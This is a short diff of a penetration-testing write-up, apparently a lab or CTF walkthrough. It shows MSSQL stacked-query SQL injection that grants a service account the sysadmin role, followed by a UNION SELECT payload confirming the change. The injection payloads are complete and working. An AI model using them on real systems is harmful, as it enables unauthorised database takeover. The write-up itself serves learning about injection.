@@ -297,7 +297,17 @@ Running the query above gave me a five second delay confirming that stacked quer
 '; EXEC('CREATE PROCEDURE sp_elevate WITH EXECUTE AS OWNER AS BEGIN EXEC sp_addsrvrolemember ''shop_svc'',''sysadmin'' END'); EXEC sp_elevate; -- -
 ```
 
-Now i will wrap the procedure creation in `EXEC` to sett 
+Now i will wrap the procedure creation in `EXEC` to set the `shop_svc` account to a sysadmin
+
+![](Pasted%20image%2020261204190733.png)
+
+```python
+' UNION SELECT '1',CAST(IS_SRVROLEMEMBER('sysadmin') AS VARCHAR(10)),'3','4','5','6' -- -
+```
+
+And now ill confirm it worked and as shown by the `1` i am now a sysadmin
+
+
 
 
 
